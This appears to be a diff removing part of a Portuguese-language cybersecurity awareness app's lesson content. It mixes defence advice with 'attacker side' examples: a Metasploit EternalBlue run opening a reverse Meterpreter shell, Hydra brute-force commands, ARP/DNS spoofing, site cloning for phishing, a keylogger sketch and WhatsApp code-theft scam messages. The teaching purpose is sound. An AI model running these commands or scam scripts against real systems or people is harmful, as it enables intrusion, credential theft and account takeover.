-                        ### Ações Práticas para Lidar com Links Maliciosos:
-
-                        1.  **Verificar a URL (Endereço do Site):**
-                            * Antes de clicar, passe o mouse sobre o link (no computador) ou pressione e segure o link (no celular) para ver a URL completa.
-                            * Compare com a URL oficial. Desconfie de erros de digitação, subdomínios estranhos (ex: \`banco.com.br.login.xyz\`) ou domínios genéricos.
-                        2.  **Desconfiar de Mensagens Incomuns:**
-                            * Se um amigo enviar um link com uma mensagem estranha ou "fora do comum" para ele, desconfie. A conta dele pode ter sido invadida. Confirme com ele por outro meio (ligação, áudio).
-                        3.  **Usar Ferramentas de Verificação de URL:**
-                            * Cole o link suspeito em serviços como o [VirusTotal](https://www.virustotal.com/gui/home/url) para verificar se ele é conhecido por ser malicioso.
-                        4.  **Nunca Baixar Arquivos de Fontes Desconhecidas:**
-                            * Links que levam a downloads diretos de arquivos (.apk, .exe, .zip) de fontes não confiáveis são altamente suspeitos.
-
-                        ### Diagrama de Verificação de Links:
-
-                        (Image of Verificação de Links)
-
-                        \`\`\`
-                        RECEBE LINK (WhatsApp/Instagram/SMS)
-                                   |
-                                   V
-                        PASSE O MOUSE / SEGURE O DEDO (Ver URL Completa)
-                                   |
-                                   V
-                        URL É OFICIAL E SEGURA (HTTPS)? --> SIM (OK)
-                                   |
-                                   V
-                                   NÃO
-                                   |
-                                   V
-                        DESCONFIE / COLE NO VIRUSTOTAL / NÃO CLIQUE
-                        \`\`\`
-                        `
-                    },
-                    {
-                        title: "5. Como Criar um Ambiente Seguro no seu Celular e PC",
-                        content: `
-                        **Introdução:** Proteger seus dispositivos é fundamental para sua segurança digital.
-                        **Simulação Real (Conceitual):** Seu PC está sem antivírus e você baixa um arquivo de um site duvidoso, resultando em infecção.
-                        **Modo Defesa:** Mantenha software atualizado, use antivírus/firewall, senhas fortes e 2FA, faça backups.
-                        **Modo Ataque (Educacional):** Atacantes exploram vulnerabilidades em sistemas desatualizados ou sem proteção básica para invadir.
-
-                        **Detalhes:** A segurança é uma camada de práticas e ferramentas. Não basta ter um antivírus, é preciso ter bons hábitos.
-
-                        ---
-
-                        ### Ações Práticas para Fortalecer a Segurança do Dispositivo:
-
-                        1.  **Manter o Sistema Atualizado:**
-                            * **Windows:** Vá em "Configurações" > "Atualização e Segurança" > "Windows Update" e clique em "Verificar se há atualizações".
-                            * **macOS:** Vá em "Preferências do Sistema" > "Atualização de Software".
-                            * **Android/iOS:** Vá em "Configurações" > "Sobre o telefone" / "Geral" > "Atualização de Software".
-                            * **Navegadores e Apps:** Mantenha-os sempre na versão mais recente.
-                        2.  **Usar Antivírus e Firewall:**
-                            * Instale e mantenha um software antivírus confiável (ex: Avast, Bitdefender, Kaspersky, Windows Defender).
-                            * Certifique-se de que o firewall do seu sistema operacional esteja ativado.
-                        3.  **Senhas Fortes e 2FA:**
-                            * Use o Gerador de Senhas do CyberGuard para criar senhas complexas.
-                            * Ative a autenticação de dois fatores (2FA) em todas as contas que oferecem.
-                        4.  **Backups Regulares:**
-                            * Faça cópias de segurança dos seus arquivos importantes em um HD externo ou serviço de nuvem seguro.
-
-                        ### Diagrama de Camadas de Defesa do Dispositivo:
-
-                        (Image of Camadas de Defesa do Dispositivo)
-
-                        \`\`\`
-                        USUÁRIO (Conscientização)
-                                   |
-                                   V
-                        DISPOSITIVO (PC/Celular)
-                                   |
-                                   V
-                        CAMADA 1: ATUALIZAÇÕES (Sistema, Apps, Navegador)
-                                   |
-                                   V
-                        CAMADA 2: ANTIVÍRUS / FIREWALL
-                                   |
-                                   V
-                        CAMADA 3: SENHAS FORTES / 2FA
-                                   |
-                                   V
-                        CAMADA 4: BACKUPS REGULARES
-                                   |
-                                   V
-                        DADOS E PRIVACIDADE (Protegidos)
-                        \`\`\`
-                        `
-                    },
-                    {
-                        title: "6. Ataques Básicos com Kali Linux (Modo Educacional)",
-                        content: `
-                        **Introdução:** Kali Linux é uma distribuição para testes de penetração e auditoria de segurança.
-                        **Simulação Real (Conceitual):** Um "hacker ético" usa ferramentas do Kali para encontrar vulnerabilidades em um sistema de teste.
-                        **Modo Defesa:** Conhecer as ferramentas usadas em ataques ajuda a entender como se defender.
-                        **Modo Ataque (Educacional):** Exploração de ferramentas como Nmap para varredura de rede, Metasploit para exploração de vulnerabilidades (em ambientes controlados).
-
-                        **Detalhes:** Este módulo é estritamente educacional para entender a perspectiva do atacante e fortalecer a defesa. Nunca use essas ferramentas em sistemas sem permissão explícita.
-
-                        ---
-
-                        ### Comandos (Conceitual) de Ferramentas de Ataque (Kali Linux):
-
-                        **Nmap (Network Mapper) - Varredura de Rede:**
-                        \`\`\`
-                        # Exemplo de varredura de portas abertas em um IP (apenas em redes autorizadas)
-                        nmap -p 1-1000 192.168.1.10
-
-                        # Exemplo de varredura de sistema operacional e serviços
-                        nmap -A 192.168.1.10
-                        \`\`\`
-                        **Explicação:** O Nmap é usado para descobrir hosts e serviços em uma rede, identificando portas abertas e sistemas operacionais. Essencial para reconhecimento.
-
-                        **Metasploit Framework - Exploração de Vulnerabilidades:**
-                        \`\`\`
-                        # Exemplo de inicialização do Metasploit console
-                        msfconsole
-
-                        # Exemplo de busca por um exploit (em ambiente de laboratório)
-                        search ms17-010
-
-                        # Exemplo de uso de um exploit e configuração de payload
-                        use exploit/windows/smb/ms17_010_eternalblue
-                        set RHOSTS 192.168.1.10
-                        set PAYLOAD windows/meterpreter/reverse_tcp
-                        set LHOST 192.168.1.100
-                        exploit
-                        \`\`\`
-                        **Explicação:** O Metasploit é uma ferramenta poderosa para desenvolver, testar e executar exploits contra sistemas vulneráveis. Permite ao atacante (ou testador de penetração) ganhar acesso a um sistema. **Uso estritamente educacional e em laboratórios.**
-
-                        ### Diagrama de Fluxo de um Teste de Penetração (Conceitual):
-
-                        (Image of Fluxo de Teste de Penetração)
-
-                        \`\`\`
-                        FASE 1: RECONHECIMENTO (Nmap, coleta de informações)
-                                   |
-                                   V
-                        FASE 2: VARREDURA (Identificação de portas/vulnerabilidades)
-                                   |
-                                   V
-                        FASE 3: EXPLORAÇÃO (Metasploit, uso de vulnerabilidades)
-                                   |
-                                   V
-                        FASE 4: PÓS-EXPLORAÇÃO (Manter acesso, coletar dados)
-                                   |
-                                   V
-                        FASE 5: RELATÓRIO (Documentar descobertas e recomendações)
-                        \`\`\`
-                        `
-                    },
-                    {
-                        title: "7. Wi-Fi Pública: Como Sniffers Pegam Seus Dados",
-                        content: `
-                        **Introdução:** Redes Wi-Fi públicas são convenientes, mas perigosas. "Sniffers" podem interceptar seus dados.
-                        **Simulação Real (Conceitual):** Você se conecta a um Wi-Fi de cafeteria e um atacante na mesma rede "ouve" todo o seu tráfego de internet.
-                        **Modo Defesa:** Evite redes públicas para transações sensíveis. Use VPN. Verifique se os sites usam HTTPS.
-                        **Modo Ataque (Educacional):** Um atacante usa um sniffer de rede (como Wireshark) para capturar pacotes de dados não criptografados em uma rede Wi-Fi pública.
-
-                        **Detalhes:** A criptografia (HTTPS, VPN) é sua melhor amiga em redes públicas.
-
-                        ---
-
-                        ### Comandos (Conceitual) de Ferramentas de Sniffing (Wireshark):
-
-                        **Wireshark - Análise de Pacotes de Rede:**
-                        \`\`\`
-                        # Exemplo de comando para iniciar o Wireshark (via terminal)
-                        # O Wireshark é uma ferramenta gráfica, mas pode ser iniciado por linha de comando
-                        wireshark
-
-                        # Exemplo de filtro para capturar apenas tráfego HTTP (não criptografado)
-                        http
-
-                        # Exemplo de filtro para capturar senhas em texto simples (apenas em ambiente de teste)
-                        http.request.method == "POST" and http.request.uri contains "login"
-                        \`\`\`
-                        **Explicação:** O Wireshark é uma ferramenta de análise de protocolo de rede que permite capturar e inspecionar pacotes de dados. Em redes não criptografadas, ele pode revelar informações que não deveriam ser públicas. **Uso estritamente educacional e em redes próprias.**
-
-                        ### Diagrama de Ataque de Sniffing em Wi-Fi Pública:
-
-                        (Image of Ataque de Sniffing)
-
-                        \`\`\`
-                        USUÁRIO <--- CONECTA A WI-FI PÚBLICA (NÃO SEGURA)
-                                   |
-                                   V
-                        DADOS (NÃO CRIPTOGRAFADOS) <---> INTERNET
-                                   ^
-                                   |
-                        ATACANTE (Com Sniffer) <--- INTERCEPTA DADOS
-                        \`\`\`
-                        `
-                    },
-                    {
-                        title: "8. Como Rastrear um Invasor Básico Usando Logs e IP",
-                        content: `
-                        **Introdução:** Após um ataque, é possível tentar rastrear o invasor usando vestígios digitais.
-                        **Simulação Real (Conceitual):** Você percebe uma atividade estranha em sua conta e verifica os logs de acesso, encontrando um IP desconhecido.
-                        **Modo Defesa:** Mantenha logs de segurança ativados. Saiba onde encontrar informações de IP e logs em seus serviços.
-                        **Modo Ataque (Educacional):** Atacantes tentam cobrir seus rastros, mas muitas vezes deixam vestígios como endereços IP em logs de servidores ou serviços.
-
-                        **Detalhes:** Rastrear invasores é complexo e geralmente requer expertise forense, mas entender o básico ajuda a fornecer informações valiosas às autoridades.
-
-                        ---
-
-                        ### Ações Práticas para Rastreamento Básico:
-
-                        1.  **Verificar Logs de Acesso:**
-                            * **Serviços Online (Google, Facebook, etc.):** Muitos serviços oferecem um histórico de atividades de login. Procure por "Atividade de Segurança", "Sessões Ativas" ou "Histórico de Login" nas configurações da sua conta.
-                            * **Roteador Doméstico:** Acesse a interface do seu roteador (geralmente \`192.168.1.1\` ou \`192.168.0.1\`) e procure por "Logs do Sistema" ou "Logs de Eventos".
-                        2.  **Identificar Endereços IP Suspeitos:**
-                            * Anote qualquer endereço IP que não reconheça ou que seja de uma localização incomum.
-                        3.  **Usar Ferramentas de Consulta de IP (WHOIS):**
-                            * Cole o IP suspeito em sites como [WHOIS DomainTools](https://whois.domaintools.com/) ou [WhatIsMyIPAddress](https://www.whatismyipaddress.com/ip-lookup) para tentar descobrir a localização geográfica aproximada e o provedor de internet.
-                        4.  **Reportar às Autoridades:**
-                            * Com as informações coletadas (IP, data/hora, descrição do incidente), registre um boletim de ocorrência na Polícia Civil (Delegacia de Crimes Cibernéticos, se houver).
-
-                        ### Diagrama de Fluxo de Rastreamento Básico:
-
-                        (Image of Fluxo de Rastreamento)
-
-                        \`\`\`
-                        INCIDENTE DE SEGURANÇA (Atividade Suspeita)
-                                   |
-                                   V
-                        COLETAR EVIDÊNCIAS (Logs de Acesso, IPs, Horários)
-                                   |
-                                   V
-                        CONSULTAR IP (Localização, Provedor)
-                                   |
-                                   V
-                        DOCUMENTAR TUDO
-                                   |
-                                   V
-                        REPORTAR ÀS AUTORIDADES
-                        \`\`\`
-                        `
-                    },
-                    {
-                        title: "9. Segurança em IoT e Dispositivos Inteligentes",
-                        content: `
-                        **Introdução:** Dispositivos IoT (Internet das Coisas) são cada vez mais comuns, mas muitas vezes vêm com vulnerabilidades de segurança.
-                        **Simulação Real (Conceitual):** Sua câmera de segurança inteligente é acessada por um estranho porque você não mudou a senha padrão.
-                        **Modo Defesa:** Mude senhas padrão, mantenha firmware atualizado, isole dispositivos IoT em uma rede separada.
-                        **Modo Ataque (Educacional):** Atacantes buscam dispositivos IoT com senhas padrão ou firmware desatualizado para criar botnets ou espionar.
-
-                        **Detalhes:** A segurança de IoT é um campo em crescimento. Pequenas ações podem fazer uma grande diferença.
-
-                        ---
-
-                        ### Ações Práticas para Segurança em IoT:
-
-                        1.  **Mudar Senhas Padrão:**
-                            * A primeira e mais importante etapa. Muitos dispositivos IoT vêm com senhas de fábrica fáceis de adivinhar (ex: admin/admin, 123456). Mude-as imediatamente para senhas fortes e únicas.
-                        2.  **Manter Firmware Atualizado:**
-                            * Verifique regularmente o site do fabricante para atualizações de firmware. Essas atualizações corrigem vulnerabilidades de segurança.
-                        3.  **Isolar Dispositivos IoT na Rede:**
-                            * Se seu roteador permitir, crie uma rede Wi-Fi separada para seus dispositivos IoT (rede de convidados ou VLAN). Isso impede que um dispositivo IoT comprometido acesse o restante da sua rede doméstica.
-                        4.  **Desativar Recursos Não Utilizados:**
-                            * Desative portas, serviços ou funcionalidades (como UPnP) que não são essenciais para o funcionamento do dispositivo.
-
-                        ### Diagrama de Segurança IoT:
-
-                        (Image of Segurança IoT)
-
-                        \`\`\`
-                        DISPOSITIVO IoT (Câmera, Lâmpada, Termostato)
-                                   |
-                                   V
-                        1. MUDAR SENHA PADRÃO
-                                   |
-                                   V
-                        2. ATUALIZAR FIRMWARE
-                                   |
-                                   V
-                        3. ISOLAR NA REDE (Wi-Fi Separada)
-                                   |
-                                   V
-                        4. DESATIVAR RECURSOS NÃO USADOS
-                                   |
-                                   V
-                        CASA INTELIGENTE SEGURA
-                        \`\`\`
-                        `
-                    },
-                    {
-                        title: "10. Privacidade de Dados e LGPD/GDPR",
-                        content: `
-                        **Introdução:** Leis como LGPD (Brasil) e GDPR (Europa) visam proteger seus dados pessoais e dar a você mais controle sobre eles.
-                        **Simulação Real (Conceitual):** Uma empresa coleta seus dados sem seu consentimento e os vende para marketing. Com a LGPD, você tem o direito de saber e pedir para apagar.
-                        **Modo Defesa:** Leia políticas de privacidade, exerça seus direitos (acesso, correção, exclusão), use ferramentas de privacidade.
-                        **Modo Ataque (Educacional):** Empresas podem ser multadas por não protegerem dados ou por usarem de forma indevida. Atacantes buscam dados pessoais para venda ou engenharia social.
-
-                        **Detalhes:** Seus dados são valiosos. Saiba seus direitos e como protegê-los.
-
-                        ---
-
-                        ### Ações Práticas para Proteger Sua Privacidade de Dados:
-
-                        1.  **Leia as Políticas de Privacidade:**
-                            * Antes de se cadastrar em um serviço ou aplicativo, dedique um tempo para ler a política de privacidade. Entenda quais dados estão sendo coletados, como serão usados e com quem serão compartilhados.
-                        2.  **Exerça Seus Direitos:**
-                            * A LGPD e GDPR dão a você direitos sobre seus dados:
-                                * **Acesso:** Peça para saber quais dados uma empresa tem sobre você.
-                                * **Correção:** Peça para corrigir dados incorretos.
-                                * **Exclusão:** Peça para apagar seus dados (direito ao esquecimento).
-                                * **Portabilidade:** Peça para transferir seus dados para outro serviço.
-                            * Use os canais de contato da empresa para exercer esses direitos.
-                        3.  **Gerencie Permissões de Aplicativos:**
-                            * No seu celular, revise as permissões de cada aplicativo (acesso a contatos, localização, microfone, câmera). Desative o que não for essencial.
-                        4.  **Use Ferramentas de Privacidade no Navegador:**
-                            * Utilize extensões de navegador que bloqueiam rastreadores (ex: uBlock Origin, Privacy Badger) e use navegadores focados em privacidade (ex: Brave, Firefox com configurações de privacidade).
-
-                        ### Diagrama de Proteção de Dados Pessoais:
-
-                        (Image of Proteção de Dados Pessoais)
-
-                        \`\`\`
-                        SEUS DADOS PESSOAIS (Nome, E-mail, CPF, Hábitos)
-                                   |
-                                   V
-                        1. LER POLÍTICAS DE PRIVACIDADE
-                                   |
-                                   V
-                        2. EXERCER DIREITOS (LGPD/GDPR)
-                                   |
-                                   V
-                        3. GERENCIAR PERMISSÕES DE APPS
-                                   |
-                                   V
-                        4. USAR FERRAMENTAS DE PRIVACIDADE
-                                   |
-                                   V
-                        PRIVACIDADE APRIMORADA
-                        \`\`\`
-                        `
-                    },
-                    {
-                        title: "11. Dark Web: O Lado Oculto da Internet",
-                        content: `
-                        **Introdução:** A internet que conhecemos (Surface Web) é apenas a ponta do iceberg. Abaixo dela, existem a Deep Web e a Dark Web.
-
-                        * **Surface Web:** Conteúdo indexado por motores de busca (Google, Bing).
-                        * **Deep Web:** Conteúdo não indexado, mas acessível com credenciais (e-mail, bancos, nuvem). É a maior parte da internet.
-                        * **Dark Web:** Uma pequena porção da Deep Web, que requer software específico para acesso (como o Tor Browser) e é projetada para o anonimato.
-
-                        **Para que Serve (Usos Legítimos e Ilegais):**
-                        A Dark Web tem usos legítimos, como:
-                        * **Anonimato e Privacidade:** Jornalistas, ativistas e cidadãos em regimes opressores podem se comunicar sem vigilância.
-                        * **Compartilhamento Seguro:** Pesquisadores e denunciantes podem compartilhar informações sensíveis de forma anônima.
-                        * **Acesso a Conteúdo Restrito:** Em países com censura, permite acessar sites bloqueados.
-
-                        No entanto, a Dark Web é mais conhecida por seus usos ilegais, como:
-                        * **Mercados Ilegais:** Venda de drogas, armas, dados roubados, documentos falsos.
-                        * **Atividades Criminosas:** Contratação de hackers, serviços de lavagem de dinheiro.
-                        * **Conteúdo Abusivo:** Material ilegal e perturbador.
-
-                        **Como Acessar (Conceitualmente):**
-                        O acesso à Dark Web geralmente é feito através de redes de anonimato como o **Tor (The Onion Router)**. O Tor roteia o tráfego de internet através de uma série de retransmissores voluntários em todo o mundo, criptografando os dados em várias camadas (como uma cebola), tornando o rastreamento da origem muito difícil.
-
-                        **Riscos de Acessar a Dark Web:**
-                        * **Exposição a Conteúdo Ilegal/Perigoso:** Você pode encontrar material que é ilegal ou perturbador.
-                        * **Malware e Vírus:** Sites na Dark Web podem hospedar malware que infecta seu dispositivo.
-                        * **Golpes e Fraudes:** É um ambiente propício para fraudes, onde é fácil ser enganado.
-                        * **Vigilância:** Embora projetada para anonimato, agências de segurança monitoram a Dark Web.
-                        * **Consequências Legais:** Participar de atividades ilegais na Dark Web pode levar a sérias consequências legais.
-
-                        **Conclusão:**
-                        A Dark Web é uma ferramenta poderosa para o anonimato, mas vem com riscos significativos. É crucial entender seus perigos e usá-la com extrema cautela, ou evitá-la completamente, a menos que você tenha um propósito legítimo e compreenda os riscos de segurança e legais envolvidos.
-
-                        ---
-
-                        ### Guia Rápido para Entender a Dark Web:
-
-                        * **O que é:** Parte da internet que não é indexada por motores de busca e requer software específico (ex: Tor) para acesso.
-                        * **Anonimato:** Principal característica, alcançado por roteamento de tráfego em múltiplas camadas de criptografia.
-                        * **Usos Legítimos:** Privacidade, comunicação segura para jornalistas/ativistas, acesso a informações censuradas.
-                        * **Usos Ilegais:** Mercados de drogas, armas, dados roubados, atividades criminosas.
-                        * **Riscos:** Malware, golpes, conteúdo ilegal, monitoramento por autoridades.
-                        * **Acesso:** Principalmente via Tor Browser.
-
-                        **Recomendação:** Para a maioria dos usuários, a Deep Web (seus e-mails, nuvem, bancos online) é o suficiente. A Dark Web deve ser explorada apenas por quem entende os riscos e tem um motivo ético e legal para fazê-lo.
-                        `
-                    }
-                ]
-            },
-            attack_techniques_module: {
-                title: "🧨 Como Eles Atacam: Técnicas de Ataque (Apenas Educacionais)",
-                techniques: [
-                    {
-                        title: "1. Phishing via E-mail, Link, QR Code",
-                        content: `
-                        **Explicação:** O atacante cria e-mails, mensagens ou QR Codes falsos que imitam fontes confiáveis (bancos, empresas). O objetivo é que a vítima clique em um link malicioso ou escaneie um QR Code que a direcione para um site falso, onde ela insere suas credenciais ou informações pessoais.
-
-                        **Exemplo Prático (Conceitual):** Você recebe um e-mail do "Netflix" pedendo para atualizar seus dados de pagamento. O e-mail e o site parecem reais, mas a URL é ligeiramente diferente.
-
-                        **Modo de Defesa Exato:**
-                        * Sempre verifique a URL completa do site.
-                        * Desconfie de e-mails com erros de português ou senso de urgência.
-                        * Use autenticação de dois fatores (2FA).
-                        * Nunca clique em links suspeitos; digite a URL diretamente no navegador.
-
-                        ---
-
-                        ### Comandos (Conceitual) para Entender o Phishing (Lado do Atacante):
-
-                        Para criar um site falso (clone) e um servidor web simples:
-                        \`\`\`
-                        # Exemplo de comando Linux/macOS para clonar um site (apenas para estudo ético)
-                        # Este comando baixa o conteúdo de uma página web
-                        wget -p -k -E -r -l 1 -F --user-agent="Mozilla/5.0" https://exemplo-site-alvo.com/login
-
-                        # Exemplo de comando para iniciar um servidor web simples (Python)
-                        # Após clonar o site, você pode servir os arquivos localmente
-                        python3 -m http.server 8000
-                        \`\`\`
-                        **Explicação:** O comando \`wget\` é usado para baixar o conteúdo de um site, criando uma cópia local. O servidor HTTP simples (\`python3 -m http.server\`) permite que o atacante hospede essa cópia falsa localmente para testar. **Isso é apenas para fins educacionais e de teste em ambientes controlados.**
-
-                        ### Diagrama de Fluxo de um Ataque de Phishing:
-
-                        (Image of Fluxo de Ataque de Phishing)
-
-                        \`\`\`
-                        USUÁRIO <--- E-MAIL/SMS FALSO (Link Malicioso)
-                                   |
-                                   V
-                        CLIQUE NO LINK
-                                   |
-                                   V
-                        SITE FALSO (Clone do Original)
-                                   |
-                                   V
-                        USUÁRIO INSERE DADOS SENSÍVEIS
-                                   |
-                                   V
-                        DADOS CAPTURADOS PELO ATACANTE
-                        \`\`\`
-                        `
-                    },
-                    {
-                        title: "2. Ataque de Força Bruta",
-                        content: `
-                        **Explicação:** O atacante tenta adivinhar senhas ou chaves de criptografia testando sistematicamente todas as combinações possíveis até encontrar a correta. Isso é feito por programas automatizados.
-
-                        **Exemplo Prático (Conceitual):** Um software tenta milhares de combinações de login/senha por segundo em uma conta online até acertar.
-
-                        **Modo de Defesa Exato:**
-                        * Use senhas longas e complexas (mistura de letras, números, símbolos).
-                        * Ative a autenticação de dois fatores (2FA).
-                        * Serviços devem ter bloqueios de conta após várias tentativas falhas.
-
-                        ---
-
-                        ### Comandos (Conceitual) para Entender Ataques de Força Bruta (Lado do Atacante):
-
-                        **Hydra - Ferramenta de Quebra de Senhas (Brute-Force):**
-                        \`\`\`
-                        # Exemplo de ataque de força bruta a um serviço SSH (apenas em ambientes de teste)
-                        hydra -L users.txt -P passwords.txt ssh://192.168.1.10
-
-                        # Exemplo de ataque de força bruta a um formulário web (phishing)
-                        hydra -V -f -l admin -P passwords.txt http-post-form "http://exemplo.com/login.php:username=^USER^&password=^PASS^:Login Failed"
-                        \`\`\`
-                        **Explicação:** Ferramentas como o Hydra automatizam a tentativa de múltiplas combinações de usuário/senha contra um serviço. \`-L\` para lista de usuários, \`-P\` para lista de senhas. **Uso estritamente educacional e em laboratórios autorizados.**
-
-                        ### Diagrama de Fluxo de um Ataque de Força Bruta:
-
-                        (Image of Fluxo de Força Bruta)
-
-                        \`\`\`
-                        ATACANTE (Software de Força Bruta)
-                                   |
-                                   V
-                        TENTATIVA 1: USUÁRIO/SENHA COMUM
-                                   |
-                                   V
-                        TENTATIVA 2: PRÓXIMA COMBINAÇÃO
-                                   |
-                                   V
-                        ... (MILHARES DE TENTATIVAS) ...
-                                   |
-                                   V
-                        SERVIÇO ALVO (Site, SSH, FTP)
-                                   |
-                                   V
-                        SE SENHA FRACA --> ACESSO CONCEDIDO
-                        \`\`\`
-                        `
-                    },
-                    {
-                        title: "3. Keylogger e Spyware",
-                        content: `
-                        **Explicação:**
-                        * **Keylogger:** Software ou hardware que registra cada tecla digitada no teclado da vítima, capturando senhas, mensagens e outras informações.
-                        * **Spyware:** Software que coleta informações sobre as atividades do usuário (histórico de navegação, e-mails, conversas) sem seu conhecimento.
-
-                        **Exemplo Prático (Conceitual):** Um keylogger instalado secretamente no seu PC registra sua senha do banco enquanto você a digita.
-
-                        **Modo de Defesa Exato:**
-                        * Use um bom antivírus e antimalware atualizado.
-                        * Evite baixar software de fontes não confiáveis.
-                        * Verifique as permissões de aplicativos no seu celular.
-                        * Faça varreduras regulares no seu sistema.
-
-                        ---
-
-                        ### Comandos (Conceitual) de Ferramentas de Keylogger (Python):
-
-                        **Exemplo de Keylogger Simples (Python - Apenas para Estudo Ético):**
-                        \`\`\`python
-                        # Este é um exemplo simplificado e não funcional para fins educacionais.
-                        # Não execute código de keylogger em máquinas não autorizadas.
-                        import keyboard # Biblioteca para capturar teclas
-
-                        def on_key_press(event):
-                            with open("log.txt", "a") as f:
-                                f.write(event.name + "\\n")
-
-                        # keyboard.on_press(on_key_press)
-                        # keyboard.wait('esc') # Aguarda a tecla 'esc' para parar
-                        \`\`\`
-                        **Explicação:** Um keylogger, como o exemplo conceitual em Python, intercepta as teclas digitadas e as salva em um arquivo. Isso permite que um atacante capture senhas, mensagens e outras informações confidenciais.
-
-                        ### Diagrama de Infecção por Spyware/Keylogger:
-
-                        (Image of Infecção por Spyware)
-
-                        \`\`\`
-                        VÍTIMA <--- BAIXA/INSTALA SOFTWARE MALICIOSO (Disguise)
-                                   |
-                                   V
-                        MALWARE (Keylogger/Spyware) INSTALADO
-                                   |
-                                   V
-                        MONITORA ATIVIDADE (Teclas, Navegação, Apps)
-                                   |
-                                   V
-                        ENVIA DADOS PARA ATACANTE
-                        \`\`\`
-                        `
-                    },
-                    {
-                        title: "4. DNS Spoofing",
-                        content: `
-                        **Explicação:** O DNS (Domain Name System) traduz nomes de sites (ex: google.com) em endereços IP. No DNS Spoofing, o atacante corrompe o cache DNS de um servidor ou dispositivo para redirecionar o tráfego de um site legítimo para um site falso controlado por ele.
-
-                        **Exemplo Prático (Conceitual):** Você digita "banco.com" e, sem saber, é redirecionado para um site falso que se parece com o do seu banco.
-
-                        **Modo de Defesa Exato:**
-                        * Verifique sempre a URL completa no navegador.
-                        * Use DNS seguro (ex: Google DNS, Cloudflare DNS).
-                        * Mantenha seu roteador seguro e atualizado.
-                        * Use HTTPS em todos os sites que puder.
-
-                        ---
-
-                        ### Comandos (Conceitual) para Entender DNS Spoofing (Lado do Atacante):
-
-                        **Arpspoof / Bettercap - Ataque ARP Spoofing (para DNS Spoofing Local):**
-                        \`\`\`
-                        # Exemplo de ataque ARP Spoofing para redirecionar tráfego (apenas em ambiente de teste)
-                        # O atacante se posiciona entre a vítima e o roteador
-                        arpspoof -i eth0 -t [IP_DA_VÍTIMA] [IP_DO_ROTEADOR]
-
-                        # Com Bettercap, para DNS Spoofing
-                        # bettercap -iface wlan0 -caplet http-reqs/dns-spoof --dns.spoof.domains example.com --dns.spoof.address 192.168.1.100
-                        \`\`\`
-                        **Explicação:** Ferramentas como Arpspoof ou Bettercap podem ser usadas para realizar um ataque de ARP Spoofing em uma rede local. Isso permite que o atacante intercepte o tráfego da vítima e, por sua vez, manipule as respostas DNS para redirecioná-la para um site falso. **Uso estritamente educacional e em laboratórios autorizados.**
-
-                        ### Diagrama de Fluxo de um Ataque de DNS Spoofing:
-
-                        (Image of Fluxo de DNS Spoofing)
-
-                        \`\`\`
-                        USUÁRIO (Digita "site.com")
-                                   |
-                                   V
-                        ROTEADOR/SERVIDOR DNS (Comprometido)
-                                   |
-                                   V
-                        ATACANTE (Redireciona para IP Falso)
-                                   |
-                                   V
-                        SITE FALSO (Em vez do Site Real)
-                        \`\`\`
-                        `
-                    },
-                    {
-                        title: "5. Ransomware Caseiro (Como Funciona)",
-                        content: `
-                        **Explicação:** Ransomware é um tipo de malware que criptografa os arquivos da vítima e exige um resgate (geralmente em criptomoedas) para descriptografá-los. Um "ransomware caseiro" seria uma simulação ou um exemplo simplificado para fins educacionais.
-
-                        **Exemplo Prático (Conceitual):** Um script simples criptografa alguns arquivos de teste em um ambiente isolado e exibe uma mensagem de resgate.
-
-                        **Modo de Defesa Exato:**
-                        * **Faça backups regulares e mantenha-os offline.**
-                        * Use um bom antivírus e antimalware.
-                        * Mantenha seu sistema e software atualizados.
-                        * Desconfie de anexos e links suspeitos.
-                        * Nunca pague o resgate.
-
-                        ---
-
-                        ### Comandos (Conceitual) de Criptografia (Para Entender Ransomware):
-
-                        **OpenSSL - Criptografia de Arquivos (Exemplo Educacional):**
-                        \`\`\`
-                        # Exemplo de criptografia de um arquivo (apenas para estudo ético)
-                        # Este comando criptografa 'meuarquivo.txt' e salva como 'meuarquivo.enc'
-                        openssl enc -aes-256-cbc -salt -in meuarquivo.txt -out meuarquivo.enc
-
-                        # Exemplo de descriptografia do arquivo
-                        openssl enc -aes-256-cbc -d -in meuarquivo.enc -out meuarquivo_descriptografado.txt
-                        \`\`\`
-                        **Explicação:** Ransomware utiliza algoritmos de criptografia fortes, como AES, para tornar os arquivos inacessíveis. Os comandos OpenSSL mostram como a criptografia e descriptografia funcionam, que é a base de um ataque de ransomware. **Nunca use isso para fins ilegais.**
-
-                        ### Diagrama de Fluxo de um Ataque de Ransomware:
-
-                        (Image of Fluxo de Ransomware)
-
-                        \`\`\`
-                        VÍTIMA <--- INFECÇÃO (E-mail, Link, Download Malicioso)
-                                   |
-                                   V
-                        RANSOMWARE INSTALADO
-                                   |
-                                   V
-                        CRIPTOGRAFA ARQUIVOS DA VÍTIMA
-                                   |
-                                   V
-                        EXIBE MENSAGEM DE RESGATE
-                                   |
-                                   V
-                        VÍTIMA PAGA (ou não) --> ARQUIVOS DESCRIPTOGRAFADOS (ou não)
-                        \`\`\`
-                        `
-                    },
-                    {
-                        title: "6. Clonagem de WhatsApp e Engenharia Social",
-                        content: `
-                        **Explicação:** Atacantes usam engenharia social para enganar a vítima a fornecer o código de verificação do WhatsApp, permitindo que eles acessem a conta da vítima em outro aparelho.
-
-                        **Exemplo Prático (Conceitual):** Você recebe uma mensagem de um número desconhecido se passando por um amigo, pedindo "por engano" um código que você recebeu por SMS. Esse código é o de verificação do WhatsApp.
-
-                        **Modo de Defesa Exato:**
-                        * **Nunca compartilhe códigos de verificação.**
-                        * Ative a verificação em duas etapas no WhatsApp (PIN).
-                        * Desconfie de mensagens urgentes ou incomuns, mesmo de contatos conhecidos.
-
-                        ---
-
-                        ### Ações Práticas para Entender a Clonagem de WhatsApp (Lado do Atacante):
-
-                        **Tática de Engenharia Social (Conceitual):**
-                        \`\`\`
-                        # ATACANTE: Envia SMS/WhatsApp para a VÍTIMA
-                        "Olá, sou do suporte técnico. Seu WhatsApp está sendo atualizado.
-                        Por favor, digite o código de 6 dígitos que você acabou de receber."
-
-                        # OU
-
-                        "Oi, sou [Nome do Amigo], troquei de número. Me manda o código que chegou pra você, por engano!"
-                        \`\`\`
-                        **Explicação:** O atacante tenta induzir a vítima a fornecer o código de verificação do WhatsApp, que é enviado por SMS quando se tenta registrar o número em um novo aparelho. Com esse código, o atacante consegue ativar a conta da vítima em seu próprio aparelho.
-
-                        ### Diagrama de Fluxo de Clonagem de WhatsApp:
-
-                        (Image of Fluxo de Clonagem de WhatsApp)
-
-                        \`\`\`
-                        ATACANTE (Tenta registrar número da VÍTIMA)
-                                   |
-                                   V
